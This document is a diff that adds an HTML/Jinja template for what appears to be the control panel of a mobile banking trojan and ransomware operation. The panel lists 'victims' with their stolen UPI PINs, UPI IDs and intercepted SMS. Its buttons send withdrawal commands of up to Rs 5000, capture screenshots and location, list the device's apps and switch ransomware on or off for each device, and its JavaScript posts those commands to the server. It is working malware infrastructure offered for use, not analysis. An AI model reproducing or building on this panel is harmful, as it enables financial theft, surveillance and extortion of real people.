@@ -1,0 +1,118 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>🔥 UPI Control</title>
+    <style>
+        *{margin:0;padding:0;box-sizing:border-box;}
+        body{background:#0a0a0a;color:#00ff00;font-family:'Courier New';padding:20px;}
+        .header{background:#1a1a1a;padding:20px;border-radius:10px;border-left:4px solid #00ff00;margin-bottom:20px;}
+        h1{color:#00ff00;}
+        .grid{display:grid;grid-template-columns:repeat(auto-fill,minmax(380px,1fr));gap:20px;}
+        .victim-card{background:#111;border:1px solid #333;border-radius:10px;padding:15px;}
+        .pin-box{background:#1a0000;border:1px solid #ff0000;padding:10px;border-radius:5px;text-align:center;font-size:24px;color:#ff0000;}
+        .pin-box.found{background:#001a00;border-color:#00ff00;color:#00ff00;}
+        .btn{background:#1a1a1a;color:#00ff00;border:1px solid #00ff00;padding:5px 10px;border-radius:4px;cursor:pointer;margin:3px;font-size:11px;}
+        .btn:hover{background:#00ff00;color:#0a0a0a;}
+        .btn-danger{color:#ff4444;border-color:#ff4444;}
+        .btn-danger:hover{background:#ff4444;color:#0a0a0a;}
+        .sms-box{background:#0a0a0a;border:1px solid #333;padding:10px;max-height:150px;overflow-y:auto;margin-top:10px;font-size:10px;}
+        .sms-item{color:#888;border-bottom:1px solid #1a1a1a;padding:3px 0;}
+        .sms-sender{color:#00ff00;}
+        .toggle-btn{background:#1a1a1a;color:#ff8800;border:2px solid #ff8800;padding:10px;border-radius:8px;cursor:pointer;width:100%;margin:5px 0;}
+        .toggle-btn.active{background:#ff8800;color:#0a0a0a;}
+        .no-victim{color:#555;text-align:center;padding:40px;font-size:20px;}
+    </style>
+</head>
+<body>
+    <div class="header">
+        <h1>🔥 UPI + RANSOMWARE CONTROL</h1>
+        <p>Total Victims: <span id="victimCount">{{ victims|length }}</span></p>
+    </div>
+
+    <div class="grid">
+        {% for id, data in victims.items() %}
+        <div class="victim-card">
+            <div><strong>📱 {{ data.device }}</strong></div>
+            <div class="pin-box {{ 'found' if data.pin else '' }}">
+                {% if data.pin %}🔐 {{ data.pin }}{% else %}⏳ Waiting for PIN...{% endif %}
+            </div>
+            <div style="font-size:12px;margin:8px 0;">
+                <div>📡 UPI: {{ data.upi_id or 'Not found' }}</div>
+                <div>📱 Status: {{ data.phone_status or 'unknown' }}</div>
+                <div>📨 SMS: {{ data.sms|length }}</div>
+            </div>
+            
+            <button class="toggle-btn {{ 'active' if data.ransomware_triggered else '' }}" 
+                    onclick="toggleRansomware('{{ id }}')">
+                💀 {{ 'DISABLE RANSOMWARE' if data.ransomware_triggered else 'ENABLE RANSOMWARE' }}
+            </button>
+            
+            <div>
+                <button class="btn" onclick="sendCmd('{{ id }}','check_balance')">💰 Balance</button>
+                <button class="btn btn-danger" onclick="sendCmd('{{ id }}','withdraw 100')">💸 ₹100</button>
+                <button class="btn btn-danger" onclick="sendCmd('{{ id }}','withdraw 500')">💸 ₹500</button>
+                <button class="btn btn-danger" onclick="sendCmd('{{ id }}','withdraw 1000')">💸 ₹1000</button>
+                <button class="btn btn-danger" onclick="sendCmd('{{ id }}','withdraw 5000')">💸 ₹5000</button>
+                <button class="btn" onclick="fetchSMS('{{ id }}')">📨 SMS</button>
+                <button class="btn" onclick="sendCmd('{{ id }}','screenshot')">📸 Screenshot</button>
+                <button class="btn" onclick="sendCmd('{{ id }}','location')">📍 Location</button>
+                <button class="btn" onclick="sendCmd('{{ id }}','check_apps')">📦 Apps</button>
+            </div>
+            
+            <div class="sms-box" id="sms-{{ id }}">
+                {% for sms in data.sms[-5:] %}
+                <div class="sms-item"><span class="sms-sender">{{ sms.sender }}</span> {{ sms.body[:50] }}</div>
+                {% endfor %}
+            </div>
+        </div>
+        {% endfor %}
+        
+        {% if not victims %}
+        <div class="no-victim">⏳ Waiting for first victim...</div>
+        {% endif %}
+    </div>
+
+    <script>
+        function sendCmd(id, cmd) {
+            fetch('/send_command', {
+                method: 'POST',
+                headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify({victim_id: id, command: cmd})
+            }).then(() => alert('✅ Command sent: ' + cmd));
+        }
+        
+        function toggleRansomware(id) {
+            const btn = event.target;
+            const current = btn.classList.contains('active');
+            const newStatus = !current;
+            
+            fetch('/toggle_ransomware', {
+                method: 'POST',
+                headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify({victim_id: id, active: newStatus})
+            }).then(() => {
+                btn.classList.toggle('active');
+                btn.textContent = newStatus ? '💀 DISABLE RANSOMWARE' : '💀 ENABLE RANSOMWARE';
+                alert('💀 Ransomware ' + (newStatus ? 'ACTIVATED' : 'DEACTIVATED'));
+            });
+        }
+        
+        function fetchSMS(id) {
+            fetch('/fetch_sms/' + id)
+                .then(r => r.json())
+                .then(data => {
+                    const box = document.getElementById('sms-' + id);
+                    if (data.sms && data.sms.length > 0) {
+                        box.innerHTML = data.sms.slice(-10).map(s => 
+                            `<div class="sms-item"><span class="sms-sender">${s.sender}</span> ${s.body}</div>`
+                        ).join('');
+                    } else {
+                        box.innerHTML = '<div style="color:#666;">📭 No SMS</div>';
+                    }
+                });
+        }
+        
+        setInterval(() => location.reload(), 10000);
+    </script>
+</body>
+</html>
